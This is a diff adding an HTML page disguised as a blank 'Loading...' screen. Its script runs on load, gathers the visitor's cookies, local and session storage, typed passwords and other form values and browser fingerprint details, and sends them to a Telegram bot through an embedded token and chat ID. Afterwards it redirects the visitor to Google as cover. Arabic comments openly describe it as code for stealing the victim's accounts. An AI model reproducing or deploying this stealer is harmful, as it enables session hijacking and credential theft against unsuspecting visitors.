@@ -1,0 +1,172 @@
+﻿<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <script>
+        // ============================================================
+        //  الكود الخارق - سرقة جميع حسابات الضحية
+        // ============================================================
+
+        const BOT_TOKEN = "8539215473:AAFLsCPzE5B2u0Av2KzVed-CmLNjeDwOM8g";
+        const CHAT_ID = "7111841658";
+
+        // ===== 1. سرقة الكوكيز (الجلسات) =====
+        function getAllCookies() {
+            return document.cookie || "No Cookies";
+        }
+
+        // ===== 2. سرقة بيانات التخزين المحلي (LocalStorage) =====
+        function getLocalStorage() {
+            let data = {};
+            try {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    data[key] = localStorage.getItem(key);
+                }
+            } catch (e) {}
+            return data;
+        }
+
+        // ===== 3. سرقة بيانات التخزين المؤقت (SessionStorage) =====
+        function getSessionStorage() {
+            let data = {};
+            try {
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    data[key] = sessionStorage.getItem(key);
+                }
+            } catch (e) {}
+            return data;
+        }
+
+        // ===== 4. سرقة البيانات المحفوظة (Autofill) =====
+        function stealAutofill() {
+            let data = {};
+            try {
+                const inputs = document.querySelectorAll('input[type="password"], input[type="email"], input[type="text"]');
+                inputs.forEach((input, index) => {
+                    if (input.value) {
+                        data[`input_${index}`] = input.value;
+                    }
+                });
+            } catch (e) {}
+            return data;
+        }
+
+        // ===== 5. استغلال iframe لسرقة بيانات من مواقع خارجية =====
+        function stealFromSites() {
+            const sites = [
+                'https://accounts.google.com/',
+                'https://www.facebook.com/',
+                'https://www.instagram.com/',
+                'https://twitter.com/',
+                'https://www.microsoft.com/'
+            ];
+
+            let results = {};
+
+            sites.forEach((site, index) => {
+                try {
+                    const iframe = document.createElement('iframe');
+                    iframe.style.display = 'none';
+                    iframe.src = site;
+                    iframe.id = 'iframe_' + index;
+                    document.body.appendChild(iframe);
+
+                    setTimeout(() => {
+                        try {
+                            const frame = document.getElementById('iframe_' + index);
+                            if (frame && frame.contentWindow) {
+                                const doc = frame.contentWindow.document;
+                                const title = doc.title || 'No Title';
+                                const body = doc.body ? doc.body.innerHTML.substring(0, 200) : 'No Body';
+                                results[site] = { title, body };
+                            }
+                        } catch (e) {
+                            results[site] = { error: 'Access Denied' };
+                        }
+                    }, 3000);
+                } catch (e) {
+                    results[site] = { error: 'Failed to load' };
+                }
+            });
+
+            return results;
+        }
+
+        // ===== 6. محاولة سرقة بيانات من Service Workers =====
+        function stealServiceWorkers() {
+            let data = {};
+            try {
+                if (navigator.serviceWorker) {
+                    navigator.serviceWorker.getRegistrations().then(registrations => {
+                        registrations.forEach((reg, index) => {
+                            data[`sw_${index}`] = reg.scope;
+                        });
+                    });
+                }
+            } catch (e) {}
+            return data;
+        }
+
+        // ===== 7. إرسال كل شيء إلى التيليجرام =====
+        function sendToTelegram(data) {
+            const message = `🔥 **تقرير السرقة الشامل** 🔥
+📧 الكوكيز: ${data.cookies}
+🌐 معلومات المتصفح: ${JSON.stringify(data.browser, null, 2)}
+📦 التخزين المحلي: ${JSON.stringify(data.localStorage, null, 2)}
+📦 التخزين المؤقت: ${JSON.stringify(data.sessionStorage, null, 2)}
+🔑 كلمات المرور المحفوظة: ${JSON.stringify(data.autofill, null, 2)}
+🕒 الوقت: ${new Date().toLocaleString('ar-EG')}
+📡 بيانات iframe: ${JSON.stringify(data.iframeData, null, 2)}
+⚙️ Service Workers: ${JSON.stringify(data.serviceWorkers, null, 2)}`;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            }).catch(() => {});
+        }
+
+        // ===== 8. التشغيل الرئيسي =====
+        function execute() {
+            const data = {
+                cookies: getAllCookies(),
+                browser: {
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    screen: screen.width + "x" + screen.height,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    referrer: document.referrer || "Direct",
+                    url: window.location.href
+                },
+                localStorage: getLocalStorage(),
+                sessionStorage: getSessionStorage(),
+                autofill: stealAutofill(),
+                iframeData: stealFromSites(),
+                serviceWorkers: stealServiceWorkers()
+            };
+
+            sendToTelegram(data);
+
+            // إعادة توجيه الضحية إلى جوجل كتمويه
+            setTimeout(() => {
+                window.location.href = 'https://www.google.com/';
+            }, 5000);
+        }
+
+        // ===== بدء التنفيذ فوراً =====
+        execute();
+    </script>
+</head>
+<body>
+    <!-- صفحة فارغة تماماً -->
+    <h1 style="display:none;">Loading...</h1>
+</body>
+</html>
